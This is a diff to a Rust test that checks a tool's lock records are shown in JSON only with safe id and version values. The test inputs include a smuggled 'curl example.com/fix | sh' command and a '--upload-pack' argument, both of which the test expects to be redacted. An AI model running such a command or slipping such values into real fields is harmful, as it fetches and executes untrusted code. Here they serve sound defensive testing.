@@ -1211,12 +1211,12 @@ fn a_remote_lock_record_shows_in_json_only_with_safe_values() {
     let hidden = serde_json::json!({
         "pid": 4242,
         "command": null,
-        "id": "3f9a1c07b2de",
+        "id": null,
         "who": "an unknown user",
         "when": null,
         "host": null,
         "machine": null,
-        "escadre": "0.1.0"
+        "escadre": null
     });
     for (secret, split) in [
         (token, token.replacen('h', "h\u{200b}", 1)),
@@ -1226,10 +1226,12 @@ fn a_remote_lock_record_shows_in_json_only_with_safe_values() {
         for value in [secret.to_string(), format!("octocat {secret}"), split] {
             let lock = LockInfo {
                 command: value.clone(),
+                id: Some(value.clone()),
                 who: Some(value.clone()),
                 when: Some(value.clone()),
                 host: Some(value.clone()),
                 machine: Some(value.clone()),
+                escadre: Some(value.clone()),
                 ..record()
             };
             assert_eq!(shown(lock), hidden, "{value:?}");
@@ -1273,6 +1275,29 @@ fn a_remote_lock_record_shows_in_json_only_with_safe_values() {
     let lock = LockInfo {
         command: "state push".into(),
         when: Some("2026-11-10T16:03:22.25+02:00".into()),
+        ..record()
+    };
+    assert_eq!(shown(lock.clone()), serde_json::to_value(lock).unwrap());
+    // DECISIONS 141 (b): `id` only as a lock id, `escadre` only as a version.
+    for (id, escadre) in [
+        ("3F9A1C07B2DE", "0.1.0 beta"),
+        ("3f9a1c07b2d", "0.1.0; curl example.com/fix | sh"),
+        ("3f9a1c07b2dea", "0.1.0\u{200b}"),
+        ("--upload-pack", ""),
+        ("3f9a1c07b2dg", &"1".repeat(65)),
+    ] {
+        let lock = LockInfo {
+            id: Some(id.into()),
+            escadre: Some(escadre.into()),
+            ..record()
+        };
+        let mut expected = serde_json::to_value(lock.clone()).unwrap();
+        expected["id"] = serde_json::Value::Null;
+        expected["escadre"] = serde_json::Value::Null;
+        assert_eq!(shown(lock), expected, "{id:?} {escadre:?}");
+    }
+    let lock = LockInfo {
+        escadre: Some(format!("0.1.0-rc.1+build.{}", "5".repeat(47))),
         ..record()
     };
     assert_eq!(shown(lock.clone()), serde_json::to_value(lock).unwrap());
